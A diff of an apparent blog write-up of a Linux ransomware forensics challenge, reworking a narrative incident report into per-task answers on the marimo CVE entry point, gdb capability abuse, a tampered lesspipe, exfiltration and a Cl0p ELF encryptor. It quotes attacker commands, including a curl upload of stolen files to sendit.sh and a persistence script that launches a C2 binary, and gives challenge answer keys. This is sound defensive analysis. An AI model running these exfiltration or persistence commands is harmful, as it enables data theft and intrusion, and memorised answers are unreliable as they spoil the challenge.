@@ -41,13 +41,7 @@ draft: false
 
 ***
 
-## 1. TL;DR
-
-A Linux server running the **marimo** Python notebook on `0.0.0.0:2718` was compromised on **15 April 2026**. The vulnerable app points to **CVE-2026-39987**, a pre-auth RCE. The attacker became root by abusing Linux capabilities on **`/usr/bin/gdb`**, planted persistence in **`/usr/bin/lesspipe`** that launches a fake `semanage` binary (C2 **`172.168.40.23:1337`**), uploaded a zip of sensitive files to **`sendit.sh`**, then ran a **Cl0p ELF** encryptor called **`gameover`**.
-
-***
-
-## 2. Scenario
+## Scenario
 
 > Applications remain one of the most significant risks to enterprise environments. In a recent incident, a ransomware attack was detected on our client's Linux server, triggering an immediate alert. The affected system was quickly isolated, and a triage process was initiated to begin analysis and support rapid business recovery.
 
@@ -55,29 +49,11 @@ The evidence is a UAC triage collection taken on 18 April 2026: a copy of the fi
 
 ***
 
-## 3. Timeline (15 April 2026, UTC)
+## Tasks
 
-| Time | Event | Source |
-| --- | --- | --- |
-| 12:07:50 | `/usr/bin/gdb` metadata changed, probably when its capabilities were set | ctime |
-| 14:16:18 | marimo server starts on `0.0.0.0:2718` (PID 2607) | server state file |
-| 16:30:36 | `gdb` accessed: privilege escalation to root | atime |
-| 16:59:22 | `/etc/selinux/semanage.sh` written | mtime |
-| 16:59:51 | `/usr/bin/semanage` written | mtime |
-| 17:01:20 | `/usr/bin/lesspipe` modified | mtime |
-| 17:03:56 | `apt install curl` | apt log, timeline |
-| 17:05:03 | `zip` accessed | atime |
-| 17:05:18 | `curl` accessed: exfiltration starts | atime |
-| 17:06:30 | `gameover` downloaded | birth time |
-| 17:06:39 | `gameover` runs, first ransom notes appear | atime, birth time |
+### Task 1: The exploited CVE
 
-Access times only keep the latest read and are not updated on every read, so the rows that rest on `atime` are weaker evidence than the rest.
-
-***
-
-## 4. Analysis
-
-### First look: the home directory and the ransom note
+> What is the CVE ID related to the remote code execution flaw in an application on the server that led to the initial compromise through this app?
 
 `irek`'s home directory holds encrypted files with `.C_I_0P` companions, a ransom note, `marimo.log` and a file oddly named `=0.23.0`.
 
@@ -85,25 +61,45 @@ Access times only keep the latest read and are not updated on every read, so the
 
 `=0.23.0` is not a version marker by itself. It contains `pip` output: running `pip install marimo>=0.23.0` without quotes makes the shell treat `>` as a redirect into a file called `=0.23.0`.
 
+**CVE-2026-39987** affects marimo before 0.23.0: the terminal WebSocket endpoint `/terminal/ws` allows remote code execution without authentication ([NVD](https://nvd.nist.gov/vuln/detail/CVE-2026-39987)).
+
+The version evidence is mixed. The installed package metadata is `marimo-0.20.4` (vulnerable), while the server state file reports `0.23.1`, the version `pip` installed a few minutes before 0.20.4 appeared. I could not reconcile the two, and I found no request log showing the exploit itself, so this entry point is an inference.
+
+**Answer:** `CVE-2026-39987`
+
+### Task 2: Onion link
+
+> What is the Onion link provided by the ransomware operators for a line of communication?
+
 The note, `README_C_I_0P.TXT`, gives two email addresses and a Tor chat link:
 
 ![Ransom note](/uploads/oldie-02.png)
 
-### Initial access: marimo
+**Answer:** `http://6v4q5w7di74grj2vtmikzgx2tnq5eagyg2cubpcnqrvvee2ijpmprzqd.onion/remote0/93868e77-1331-411a-9643-dc9ad26a5095?secret=lasalle`
 
-**CVE-2026-39987** affects marimo before 0.23.0: the terminal WebSocket endpoint `/terminal/ws` allows remote code execution without authentication ([NVD](https://nvd.nist.gov/vuln/detail/CVE-2026-39987)).
+### Task 3: Last execution of the app
 
-The version evidence is mixed. The installed package metadata is `marimo-0.20.4` (vulnerable), while the server state file reports `0.23.1`, the version `pip` installed a few minutes before 0.20.4 appeared. I could not reconcile the two, and I found no request log showing the exploit itself, so this entry point is an inference.
+> To narrow down the attack timeline, what is the last execution time in UTC of the vulnerable application on the server?
 
 An application that runs usually leaves a fresh log or state file behind. Filtering the timeline for `marimo` shows `~/marimo.log` and `~/.local/state/marimo/servers/0.0.0.0_2718.json` created together. The JSON records `started_at` **2026-04-15 14:16:18**, the last execution of the app.
 
 ![marimo entries in the timeline](/uploads/oldie-03.png)
 
-### Privilege escalation: gdb capabilities
+**Answer:** `2026-04-15 14:16:18`
+
+### Task 4: Privilege escalation vector
+
+> Which binary file was identified as a privilege escalation vector that allowed the attacker to gain root access?
 
 SUID checks are not enough here. UAC's `system/getcap.txt` shows that `gdb` holds `cap_setuid` and `cap_setgid`:
 
 ![getcap output](/uploads/oldie-04.png)
+
+**Answer:** `/usr/bin/gdb`
+
+### Task 5: Time of root access
+
+> When did the attacker achieve vertical privilege escalation?
 
 A debugger with `cap_setuid` can switch to UID 0 from its embedded Python, a [well-known GTFOBins technique](https://gtfobins.github.io/gtfobins/gdb/). The binary's last access is **16:30:36**:
 
@@ -111,7 +107,13 @@ A debugger with `cap_setuid` can switch to UID 0 from its embedded Python, a [we
 
 The files the attacker wrote afterwards (`semanage.sh`, `semanage`, `lesspipe`, `gameover`) are owned by **UID 0 but GID 1000**. That fits a shell that changed its user ID to root while keeping `irek`'s group. The history also shows `rm linpeas.sh`, an enumeration script that flags this kind of misconfiguration.
 
-### Persistence: a tampered lesspipe
+Access time only keeps the latest recorded read, so treat it as weaker evidence than a log entry.
+
+**Answer:** `2026-04-15 16:30:36`
+
+### Task 6: Persistence trigger
+
+> After gaining root access on the system, the attacker established stealth persistence by tampering with a system script. What is the full path of the binary involved in triggering this persistence mechanism?
 
 Filtering `/usr/bin` for modified files during the attack window surfaces two entries that stand out: `semanage` and `lesspipe`.
 
@@ -121,7 +123,13 @@ Filtering `/usr/bin` for modified files during the attack window surfaces two en
 
 ![Injected line in lesspipe](/uploads/oldie-07.png)
 
-So viewing a `.tar.gz` with `less` also runs `/etc/selinux/semanage.sh`, which starts the binary in the background:
+**Answer:** `/usr/bin/lesspipe`
+
+### Task 7: Executed file
+
+> What file was configured to be executed whenever the persistence mechanism would trigger?
+
+With that line in place, viewing a `.tar.gz` with `less` also runs `/etc/selinux/semanage.sh`, which starts the binary in the background:
 
 ![semanage.sh](/uploads/oldie-08.png)
 
@@ -132,11 +140,23 @@ nohup /usr/bin/semanage  >/dev/null 2>&1 &
 exit 0
 ```
 
+**Answer:** `/etc/selinux/semanage.sh`
+
+### Task 8: C2 address
+
+> What is the C2 IP address and port used by the attacker to receive connections from the compromised system?
+
 The names imitate real SELinux tooling. Hybrid Analysis scores the 30 MB `semanage` binary 100/100 malicious and shows it connecting to **`172.168.40.23:1337`** over TCP:
 
 ![Hybrid Analysis network activity](/uploads/oldie-09.png)
 
-### Exfiltration
+SHA-256 of `semanage`: `afc301d270c0c01567cc2205b0974daefc643bcc7a233c21d5350b912120becd`
+
+**Answer:** `172.168.40.23:1337`
+
+### Task 9: Exfiltration command
+
+> What is the full command used to exfiltrate data from the system?
 
 `irek`'s `.bash_history` records the whole sequence:
 
@@ -148,9 +168,19 @@ curl sendit.sh -T gegheiogow.zip
 rm gegheiogow.zip
 ```
 
+**Answer:** `curl sendit.sh -T gegheiogow.zip`
+
+### Task 10: Start of exfiltration
+
+> At what exact time did the exfiltration of internal data to an external location begin?
+
 `curl` was installed at 17:03:56 and last accessed at **17:05:18**, which is when the upload began. The archive held the `Important_Stuff/htb_stuff_sensitve` folder: certifications, company overview, subscription plans and user profiles.
 
-### Impact: the encryptor
+**Answer:** `2026-04-15 17:05:18`
+
+### Task 11: The encryptor
+
+> Following the data exfiltration phase, the attacker initiated the final stage of the attack. What is the full path of the ransomware encryptor?
 
 From the same history, the attacker moved into a folder meant for sound files and fetched the payload:
 
@@ -163,9 +193,13 @@ chmod +x gameover
 
 The encryptor's path is **`/home/irek/.local/share/sounds/gameover`**, a statically linked 32-bit ELF. Ransom notes appear across the file system from 17:06:39.
 
-***
+SHA-256 of `gameover`: `1c3de9c1624969f1d6d12837147a84aeacdc869e7b674cc885c51ab028371f9f`
 
-## 5. Recovery
+**Answer:** `/home/irek/.local/share/sounds/gameover`
+
+### Task 12: Fifth user profile
+
+> The exfiltrated data includes user profile–related sensitive information. What is the points value associated with the fifth user profile?
 
 The `.C_I_0P` extension matches the Linux variant of Cl0p, whose encryption is flawed. SentinelOne published a [decryptor](https://github.com/SentineLabs/Cl0p-ELF-Decryptor) that reads each `.C_I_0P` key file and writes a `.decrypted_by_S1` copy next to the encrypted file.
 
@@ -175,43 +209,11 @@ The recovered user profiles show what left the server. The fifth profile, for ex
 
 ![Recovered user profile](/uploads/oldie-11.png)
 
-***
-
-## 6. IOCs
-
-| Type | Value |
-| --- | --- |
-| C2 | `172.168.40.23:1337/tcp` |
-| Exfiltration | `sendit.sh` |
-| Payload URL | `http://sendit.sh/Hi4a7/gameover` |
-| `/usr/bin/semanage` SHA-256 | `afc301d270c0c01567cc2205b0974daefc643bcc7a233c21d5350b912120becd` |
-| `gameover` SHA-256 | `1c3de9c1624969f1d6d12837147a84aeacdc869e7b674cc885c51ab028371f9f` |
-| Persistence | `/usr/bin/lesspipe` (modified), `/etc/selinux/semanage.sh` |
-| File artefacts | `*.C_I_0P`, `README_C_I_0P.TXT` |
-| Email | `unlock@support-mult.com`, `unlock@rsv-box.com` |
-| Onion chat | `http://6v4q5w7di74grj2vtmikzgx2tnq5eagyg2cubpcnqrvvee2ijpmprzqd.onion/remote0/93868e77-1331-411a-9643-dc9ad26a5095?secret=lasalle` |
+**Answer:** `6689`
 
 ***
 
-## 7. MITRE ATT&CK
-
-| Technique | Evidence |
-| --- | --- |
-| T1190 Exploit Public-Facing Application | marimo exposed on `0.0.0.0:2718` |
-| T1059.004 Unix Shell | shell commands in `.bash_history` |
-| T1548.001 Abuse Elevation Control Mechanism | capabilities on `gdb` |
-| T1554 Compromise Host Software Binary | injected line in `lesspipe` |
-| T1036.005 Match Legitimate Name or Location | fake `semanage`, payload in `sounds/` |
-| T1571 Non-Standard Port | C2 on port 1337 |
-| T1105 Ingress Tool Transfer | `wget` of `gameover` |
-| T1560.001 Archive via Utility | `zip -r` |
-| T1567 Exfiltration Over Web Service | `curl -T` to `sendit.sh` |
-| T1070.004 File Deletion | `rm linpeas.sh`, `rm gegheiogow.zip` |
-| T1486 Data Encrypted for Impact | Cl0p ELF encryptor |
-
-***
-
-## 8. Lessons learned
+## Lessons learned
 
 **Where I got stuck**
 
@@ -227,7 +229,7 @@ The recovered user profiles show what left the server. The fifth profile, for ex
 
 ***
 
-## 9. References
+## References
 
 - [NVD: CVE-2026-39987](https://nvd.nist.gov/vuln/detail/CVE-2026-39987)
 - [GTFOBins: gdb](https://gtfobins.github.io/gtfobins/gdb/)
